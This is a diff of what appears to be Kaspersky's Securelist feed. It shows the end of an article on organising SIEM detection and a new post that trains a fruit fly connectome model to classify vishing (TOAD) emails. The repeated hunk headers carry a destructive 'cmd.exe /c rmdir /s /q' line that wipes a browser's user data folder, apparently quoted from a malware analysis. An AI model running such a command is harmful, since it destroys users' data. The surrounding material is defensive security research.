style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/div&gt;&lt;/div&gt;&lt;/div&gt;
+&lt;div data-id="7867"&gt;&lt;div&gt;&lt;div&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 709px) 100vw, 709px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1.png 709w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-243x300.png 243w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-284x350.webp 284w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185646/ml-algorithm-for-detecting1-227x280.webp 227w" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/div&gt;&lt;div&gt;&lt;img alt="Sample Windows events with IDs 4624 and 4625" decoding="async" sizes="auto, (max-width: 419px) 100vw, 419px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2.png 419w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-237x300.png 237w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-277x350.webp 277w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/08185709/ml-algorithm-for-detecting2-221x280.webp 221w" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/div&gt;&lt;/div&gt;&lt;/div&gt;
 &lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Sample Windows events with IDs 4624 and 4625&lt;/em&gt;&lt;/p&gt;
 &lt;p&gt;Key fields for detection:&lt;/p&gt;
 &lt;ul&gt;
@@ -1598,7 +1230,7 @@ cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\360se6\User Data\Default
 &lt;li&gt;&lt;strong&gt;Manage results:&lt;/strong&gt; what happens to an event after a correlation rule triggers, and how do we bridge the gap between threat detection and actual response?&lt;/li&gt;
 &lt;/ul&gt;
 &lt;p&gt;The security incident detection lifecycle can be represented as a diagram — see the figure below. It’s built on two closely linked elements: telemetry and detection logic. Beyond the basic configuration, all SIEM elements require ongoing work: they need to be enriched with context and checked for effectiveness, and their results need to be saved and reused.&lt;/p&gt;
-&lt;div id="attachment_122446" style="width: 1034px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM.png"&gt;&lt;img alt="" aria-describedby="caption-attachment-122446" decoding="async" fetchpriority="high" sizes="(max-width: 1024px) 100vw, 1024px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1024x490.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1024x490.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-300x143.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-768x367.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1536x734.png 1536w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-732x350.webp 732w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-740x354.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-586x280.webp 586w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-800x383.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM.png 1920w" title="Tasks related to SIEM" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122446"&gt;Tasks related to SIEM artifacts&lt;/p&gt;&lt;/div&gt;
+&lt;div id="attachment_122446" style="width: 1034px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM.png"&gt;&lt;img alt="" aria-describedby="caption-attachment-122446" decoding="async" sizes="(max-width: 1024px) 100vw, 1024px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1024x490.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1024x490.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-300x143.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-768x367.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-1536x734.png 1536w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-732x350.webp 732w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-740x354.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-586x280.webp 586w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM-800x383.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140706/Tasks-related-to-SIEM.png 1920w" title="Tasks related to SIEM" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122446"&gt;Tasks related to SIEM artifacts&lt;/p&gt;&lt;/div&gt;
 &lt;p&gt;Without a systematic approach to these tasks, SOCs are slower to mature. Without clear effectiveness criteria and procedures, the team pulls in different directions and the whole system delivers less. Engineers onboard sources without knowing which rules analysts need. Rules are written ad hoc to put out immediate fires, and response operates separately from monitoring.&lt;/p&gt;
 &lt;p&gt;To streamline SIEM management and start measuring effectiveness, you need a methodological foundation. The next section covers the principles for building this foundation and for defining requirements for data sources and correlation rules.&lt;/p&gt;
 &lt;h2 id="how-to-bring-order-to-siem-operations-a-step-by-step-approach"&gt;How to bring order to SIEM operations: a step-by-step approach&lt;/h2&gt;
@@ -1737,7 +1369,7 @@ cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\360se6\User Data\Default
 &lt;p&gt;An approved data retention policy that accounts for stream criticality and load, and configured integration channels with the security ecosystem (to pass SIEM results to adjacent systems).&lt;/p&gt;
 &lt;h2 id="checklist"&gt;Checklist&lt;/h2&gt;
 &lt;p&gt;Use this checklist to apply the structured approach and stay on track while operating your SIEM.&lt;/p&gt;
-&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM.png"&gt;&lt;img alt="" decoding="async" sizes="(max-width: 1024px) 100vw, 1024px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1024x288.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1024x288.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-300x84.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-768x216.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1536x432.png 1536w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1244x350.webp 1244w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-740x208.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-996x280.webp 996w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-800x225.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM.png 1920w" title="Checklist SIEM" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
+&lt;p&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM.png"&gt;&lt;img alt="" decoding="async" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1024x288.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1024x288.png 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-300x84.png 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-768x216.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1536x432.png 1536w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-1244x350.webp 1244w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-740x208.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-996x280.webp 996w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM-800x225.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18140818/Checklist-SIEM.png 1920w" title="Checklist SIEM" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;/p&gt;
 &lt;h4 id="step-1-foundation-what-to-collect-and-detect"&gt;Step 1. Foundation (what to collect and detect)&lt;/h4&gt;
 &lt;ul&gt;
 &lt;li&gt;Identify relevant threats and prioritize them by criticality.&lt;/li&gt;
@@ -1775,5 +1407,109 @@ cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\360se6\User Data\Default
       <category>Linux</category>
       <pubDate>Mon, 21 Dec 2026 10:00:34 +0000</pubDate>
     <media:thumbnail url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18135556/siem_2_securelist-featured_1200x600_x2-990x400.jpg" /><media:content url="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/18135556/siem_2_securelist-featured_1200x600_x2-990x400.jpg" medium="image" type="image/jpeg" /><dc:creator>Andrey Tamoykin, Kaspersky Security Services</dc:creator></item>
+    <item>
+      <title>How I taught a fly to detect vishing emails</title>
+      <link>https://securelist.com/fruit-fly-connectome-versus-vishing-emails/122441/</link>
+      <description>Introduction In September 2026, Google Research published a report presenting the outcome of nearly a decade of work: the complete connectome of the Drosophila fruit fly.</description>
+      <content:encoded>&lt;p&gt;&lt;img alt="" decoding="async" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/21083830/fly-connectome-featured-image-990x400.jpg" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/p&gt;&lt;h2 id="introduction"&gt;Introduction&lt;/h2&gt;
+&lt;p&gt;In September 2026, Google Research &lt;a href="https://research.google/blog/a-connectomics-milestone-mapping-the-complete-male-fruit-fly-brain/" rel="noopener noreferrer" target="_blank"&gt;published a report&lt;/a&gt; presenting the outcome of nearly a decade of work: the complete connectome of the Drosophila fruit fly. A connectome is a comprehensive map of neural connections that describes the number of neurons and synapses, as well as the structure of this network. It’s essentially a wiring diagram of the brain, but it doesn’t describe neuron physiology or modulation, so the study shouldn’t be treated as a manual on how a fly’s brain works. Even so, it didn’t take long before the fruit fly was &lt;a href="https://www.tomshardware.com/software/programming/google-maps-entire-brain-and-central-nervous-system-of-adult-male-fruit-fly-software-engineers-immediately-make-it-run-doom-ai-powered-3d-model-of-over-166-000-neurons-can-also-play-super-mario-64" rel="noopener noreferrer" target="_blank"&gt;taught to play&lt;/a&gt; DOOM and Super Mario 64, and even to &lt;a href="https://www.ibm.com/think/news/fruit-fly-connectome-brain-map-minecraft-doom" rel="noopener noreferrer" target="_blank"&gt;bet on the stock market&lt;/a&gt;. As a spam analysis expert, I was primarily interested in whether a fruit fly’s brain could help categorize email threats. I’ll skip ahead and answer that question right away: yes, it can, but with certain caveats. In this post, I’ll explain how I used a fly’s connectome to detect vishing, and why this isn’t the most effective way to protect email.&lt;/p&gt;
+&lt;h2 id="fly-vs-toad"&gt;Fly vs. toad&lt;/h2&gt;
+&lt;p&gt;To run an experiment like this, we first need to define a dataset. One of the fruit fly’s predators in the food chain is the toad. So I decided to train the Drosophila connectome on TOAD attacks. TOAD (telephone-oriented attack delivery) combines social engineering and phishing techniques, where cybercriminals use various communication channels to get the victim to make a phone call. Let’s look at an email attack as an example. The attacker sends the victim an email that’s styled as a notification from some service and contains a phone number. The user is asked to call this number to resolve an issue: claim a refund, cancel an order, renew a subscription, or the like. During the call, the attacker may trick the victim into giving away their bank card details or persuade them to install software on their device that turns out to be malicious. TOAD attacks are a form of vishing that often relies on mass phishing emails as its delivery vector, which means samples regularly end up in our spam traps. As a result, we’ve collected a corpus large enough to build a dataset.&lt;/p&gt;
+&lt;div id="attachment_122461" style="width: 1387px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1.jpeg"&gt;&lt;img alt="Sample TOAD email" aria-describedby="caption-attachment-122461" decoding="async" fetchpriority="high" sizes="(max-width: 1377px) 100vw, 1377px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1.jpeg" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1.jpeg 1377w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-300x108.jpeg 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-1024x370.jpeg 1024w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-768x277.jpeg 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-970x350.webp 970w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-740x267.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-776x280.webp 776w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195127/fruit-fly-connectome-versus-vishing-emails1-800x289.webp 800w" title="fruit-fly-connectome-versus-vishing-emails1" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122461"&gt;Sample TOAD email&lt;/p&gt;&lt;/div&gt;
+&lt;h2 id="training"&gt;Training&lt;/h2&gt;
+&lt;p&gt;Essentially, a connectome can be viewed as a &lt;a href="https://en.wikipedia.org/wiki/Recurrent_neural_network" rel="noopener noreferrer" target="_blank"&gt;recurrent neural network&lt;/a&gt; (RNN), which means that the experiment in training a fly’s brain can be treated as a machine learning task. RNNs are often trained using standard backpropagation through time (BPTT). This approach updates the RNN’s preset parameters, including weights, to adjust its computations. However, implementing this algorithm for a small experiment would be too costly and time-consuming, so I decided to try &lt;a href="https://arxiv.org/html/2412.13212v1" rel="noopener noreferrer" target="_blank"&gt;reservoir computing&lt;/a&gt; instead. With this approach, the network, that is, the Drosophila connectome, remains fixed, and only one of its components is trained: the readout layer.&lt;/p&gt;
+&lt;p&gt;A simple example can show the advantage of this approach. Imagine we’re standing by a small pond and throwing stones into it. When a stone hits the water, waves spread across the surface of the pond. The heavier the stone, the bigger the wave. We throw the stones in a certain rhythm, so the waves overlap and form a pattern. Let’s place several water level sensors around the edges of the pond and give the whole system a logical rule: if a sensor reading is above a certain threshold, the stones are being thrown frequently. So, we know nothing about the pond itself, but we’ve learned to read its state from the movement of the waves. Returning to our experiment, let’s map these concepts: the pond in this example is the network of connectome neurons, the stones are words from emails, the waves are the state of the network, the sensors are readout neurons (more on them later), and the rule is logistic regression. When we train an entire RNN, we dig up the pond again every time: we know its size, shape, and depth, and we put up barriers so that the waves spread the way we need them to. As already mentioned, this approach is quite complex and time-consuming, so to save resources, I decided to train only a part of the system rather than all of it, and reservoir computing was perfect for this. Time to assemble the dataset, code the decision logic, and run the model!&lt;/p&gt;
+&lt;h2 id="ml-model"&gt;ML model&lt;/h2&gt;
+&lt;p&gt;The Drosophila connectome consists of &lt;a href="https://www.biorxiv.org/content/10.1101/2025.10.09.680999v2" rel="noopener noreferrer" target="_blank"&gt;166,691 neurons&lt;/a&gt;. Of these, I used only the mushroom body, the structure in the fly’s brain that’s responsible for associative learning. It’s worth noting that the connectome itself doesn’t specify cell types. They’re listed in a separate annotation table in the &lt;a href="https://flywire.ai/" rel="noopener noreferrer" target="_blank"&gt;FlyWire database&lt;/a&gt;, which contains descriptions of connectome elements and datasets of neurons and synapses. Using this table, I selected three classes of neurons:&lt;/p&gt;
+&lt;table&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;strong&gt;Name&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;Count&lt;/strong&gt;&lt;/td&gt;
+&lt;td&gt;&lt;strong&gt;Description&lt;/strong&gt;&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Kenyon cells&lt;/td&gt;
+&lt;td&gt;5,177&lt;/td&gt;
+&lt;td&gt;Sensory information processing cells; in our case, the primary input&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;MBON&lt;/td&gt;
+&lt;td&gt;96&lt;/td&gt;
+&lt;td&gt;Mushroom body output neurons&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;DAN&lt;/td&gt;
+&lt;td&gt;331&lt;/td&gt;
+&lt;td&gt;Dopaminergic neurons, the training signal&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;The plan was simple: to replicate the fly’s actual learning circuit. It works as follows. First, olfactory information reaches the Kenyon cells (KCs) from the projection neurons (PNs) of the antennal lobe. These are the main relay neurons of the insect olfactory system, which pass information about odors to the mushroom body. Each KC collects input from a small random set of these neurons. A regulatory mechanism involving APL (anterior paired lateral) neurons then kicks in: it triggers global inhibition that leaves only a few percent of the cells active. The result is a sparse stimulus code, meaning only a small fraction of all neurons respond to each individual signal. During learning, dopaminergic neurons (DANs) modulate KC→MBON synapses, that is, change their strength. As a result, MBON activity comes to encode the valence of the stimulus, which influences whether the fly chooses to approach an object or avoid it. That’s how a fly learns.&lt;/p&gt;
+&lt;p&gt;We replicated the architecture of this circuit using 5,604 neurons instead of 167,000. Information enters through the Kenyon cells: we input synthetic patterns that mimic signals from olfactory projection neurons. KCs transform input signals into a high-dimensional sparse code with many individual features that make it possible to tell stimuli apart. The output is read from the MBONs. However, the learning mechanism differs from the one described above: the synaptic weights remain fixed, and the network itself forms a reservoir where the computations are performed. Only the readout layer, which takes its data from the MBONs, is trained.&lt;/p&gt;
+&lt;h2 id="initial-result"&gt;Initial result&lt;/h2&gt;
+&lt;p&gt;To evaluate the model’s performance, we can define two key questions.&lt;/p&gt;
+&lt;p&gt;The first question is a practical one: does a connectome-based classifier produce more accurate results than the classical approach? As a baseline for comparing the outputs, I used TF-IDF (term frequency–inverse document frequency) with logistic regression. TF-IDF is a statistical measure of how significant a particular word is relative to all words in a text.&lt;/p&gt;
+&lt;p&gt;The second question is far more interesting: do we really need a fly’s brain, or is a random graph with the same characteristics enough to solve our task? To answer this question, I added a control model: the same network, but with the connection targets randomly shuffled. It retains all the parameters of the connectome-based model: the number of neurons and synapses, the weight distribution, and the share of inhibitory connections. The only change is what’s connected to what.&lt;/p&gt;
+&lt;p&gt;Initial results were disappointing.&lt;/p&gt;
+
+&lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Accuracy comparison of three models, first stage (&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195432/01-en-fly-charts.png" rel="noopener noreferrer" target="_blank"&gt;download&lt;/a&gt;)&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;The classifier’s accuracy didn’t even reach 0.7, while TF-IDF scored above 0.9. More interestingly still, the randomly rewired graph performed better than the connectome model.&lt;/p&gt;
+&lt;p&gt;Now let’s compare the time it takes to check a single message: the connectome is hundreds of times slower than TF-IDF.&lt;/p&gt;
+
+&lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Time needed to check one email, three models, ms, first stage (&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20195629/02-en-fly-charts.png" rel="noopener noreferrer" target="_blank"&gt;download&lt;/a&gt;)&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;A dismal result. But is it really all that bad?&lt;/p&gt;
+&lt;h2 id="whats-the-problem"&gt;What’s the problem?&lt;/h2&gt;
+&lt;p&gt;The first version of the model performed poorly for two reasons:&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;Narrow MBON bottleneck&lt;/strong&gt;. Instead of thousands of features, as with TF-IDF, we get only 192 (96*2). A fly doesn’t need any more than that: “danger or treat” can be encoded in a few bits, but text classification is a slightly more complex task.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Long email texts&lt;/strong&gt;. The reservoir has a fading memory: a word’s contribution decreases roughly geometrically with each subsequent word, and after 20 or 30 words, it becomes negligible in the overall score. For an email of several hundred words, this means that the final score reflects only the nature of the email’s ending, while averaging across the entire sequence blurs individual computations: for example, the beginning of the email can no longer be discerned.&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;I solved the first problem by adding Kenyon cells to the readout layer. Previously, KCs were only responsible for the sparse representation of input data, but now they also help generate features for the classifier. This gave the model 10,546 features instead of 192 (5,177 KC*2 + 96 MBON*2), which significantly increased detection granularity. Another option was to increase the number of MBONs. However, by doing so, we would have strayed from the original goal of the experiment. Our model would then no longer resemble a real neural map of a fly, since the number of MBONs in the Drosophila connectome is limited.&lt;/p&gt;
+&lt;p&gt;To solve the second problem, I added windows with mean and max aggregation. Let me explain the windowing approach in more detail.&lt;/p&gt;
+&lt;h2 id="solution-windows"&gt;Solution: windows&lt;/h2&gt;
+&lt;p&gt;The reservoir reads the email text word by word, and we can calculate how its memory fades using the exponential moving average (EMA) formula. In our context, this is also the difference equation for a discrete-time &lt;a href="https://en.wikipedia.org/wiki/Leaky_integrator" rel="noopener noreferrer" target="_blank"&gt;leaky integrator&lt;/a&gt;:&lt;/p&gt;
+&lt;pre&gt;x(t) = (1−a) * x(t−1) + a * tanh(W·x(t−1) + W_in·u(t) + b)&lt;/pre&gt;
+&lt;p&gt;where &lt;code&gt;a&lt;/code&gt; is the leak rate, &lt;code&gt;t&lt;/code&gt; is the current step, and &lt;code&gt;t–1&lt;/code&gt; is the previous step. The &lt;code&gt;tanh&lt;/code&gt; term is the state update equation of an RNN, in our case an echo state network (ESN), that is, a network with fixed weights. By repeatedly applying &lt;code&gt;tanh&lt;/code&gt; at each step, the network performs a sequence of nonlinear transformations over time, accumulating the input history in its state.&lt;/p&gt;
+&lt;p&gt;The typical range for the leak rate is approximately 0.1–0.5, so we can use the middle value of 0.3 for our calculations. Let’s take one neuron and use &lt;code&gt;f(t)&lt;/code&gt; to denote what the input value dictates to it at step &lt;code&gt;t&lt;/code&gt; (the &lt;code&gt;tanh&lt;/code&gt; in the formula). For simplicity, we’ll count each word as one time step. This gives us the following formula:&lt;/p&gt;
+&lt;pre&gt;new state = 0.7 * old state + 0.3 * f(input value)&lt;/pre&gt;
+&lt;p&gt;Then the decay coefficient for the first word is calculated as follows:&lt;/p&gt;
+&lt;p&gt;If &lt;code&gt;f(1)&lt;/code&gt; = 1.0, then &lt;code&gt;x(1)&lt;/code&gt; = 0.7 * 0 + 0.3 * 1.0 = &lt;strong&gt;0.300&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;For the second word:&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;f(2)&lt;/code&gt; = 0.5; &lt;code&gt;x(2)&lt;/code&gt; = 0.7 * 0.300 + 0.3 * 0.5 = 0.210 + 0.150 = &lt;strong&gt;0.360&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;For the third:&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;f(3)&lt;/code&gt; = −0.8; &lt;code&gt;x(3)&lt;/code&gt; = 0.7 * 0.360 + 0.3 * (−0.8) = 0.252 − 0.240 = &lt;strong&gt;0.012&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;For the fourth:&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;f(4)&lt;/code&gt; = 0.0; &lt;code&gt;x(4)&lt;/code&gt; = 0.7 * 0.012 + 0.3 * 0 = &lt;strong&gt;0.008&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;With each subsequent step, the first word’s contribution is multiplied by 0.7. The initial contribution of 0.300 drops to 0.210 (70% of the original) at the second step and to 0.147 (49%) at the third. By the twentieth word, it’s just 0.00034.&lt;/p&gt;
+&lt;p&gt;The general form of the decay formula can be written as follows:&lt;/p&gt;
+&lt;pre&gt;x(t) = 0.3 * [ f(t) + 0.7*f(t−1) + 0.49*f(t−2) + 0.343*f(t−3) + … ]&lt;/pre&gt;
+&lt;p&gt;In a real check, we need to calculate two time steps per word, that is, multiply not by 0.7 but by 0.49 (0.7 * (0.7 * x) = 0.49 * x). After ten steps, the weight of the first word will already be less than 0.1% of the original, and after twenty, it’ll be negligible. By the end of the calculations, only the bottom of the email will carry any real weight – and that most likely contains a signature and other boilerplate. We could try the opposite and take only the beginning of the email. However, this approach won’t work either: that snippet would only capture a greeting like “Hello Dear How are you?”, which is irrelevant to the experiment.&lt;/p&gt;
+&lt;p&gt;To solve this problem, I started using windows: I split the email into partially overlapping fragments and ran these windows through the reservoir separately. For small windows, decay isn’t critical: with this approach, the first word in a short segment still carries real weight.&lt;/p&gt;
+&lt;p&gt;Each window outputs its own features (&lt;code&gt;f(t)&lt;/code&gt;), which we then analyze using two metrics:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;Mean.&lt;/strong&gt; If an email looks like business correspondence, the average score across all windows won’t raise any suspicion either. Because the text is divided into smaller parts, the mean value helps assess the overall character of the document.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Maximum across windows.&lt;/strong&gt; For each feature, we take its highest value across all windows. The maximum answers the question: “Is there at least one place in the email that raises suspicion?” If four windows are fragments of an email with text about paying for purchases, and the fifth says “call this number to cancel a $100,000 transaction”, the mean will smooth this out, but the maximum will preserve it.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;This way, we get twice as many results, which answer two different questions: “What’s the overall nature of the text?” and “Does it contain signs of vishing?”&lt;/p&gt;
+&lt;h2 id="final-result"&gt;Final result&lt;/h2&gt;
+&lt;p&gt;After all the changes and experiments, it finally paid off: the model’s accuracy reached 0.94! That’s on par with the TF-IDF approach and better than the control model with shuffled “wiring”.&lt;/p&gt;
+
+&lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Accuracy comparison of three models, second stageе (&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20200108/03-en-fly-charts.png" rel="noopener noreferrer" target="_blank"&gt;download&lt;/a&gt;)&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;However, accuracy alone isn’t enough to judge how effective an algorithm is. The optimized model did start producing good results, but we should also consider criteria such as model training time and the time needed to check one email.&lt;/p&gt;
+
+&lt;p style="text-align: center;font-style: italic;font-weight: normal;margin-top: -10px;"&gt;&lt;em&gt;Time needed to train three models, s, second stage (&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/20200306/04-en-fly-charts.png" rel="noopener noreferrer" target="_blank"&gt;download&lt;/a&gt;)&lt;/em&gt;&lt;/p&gt;
+
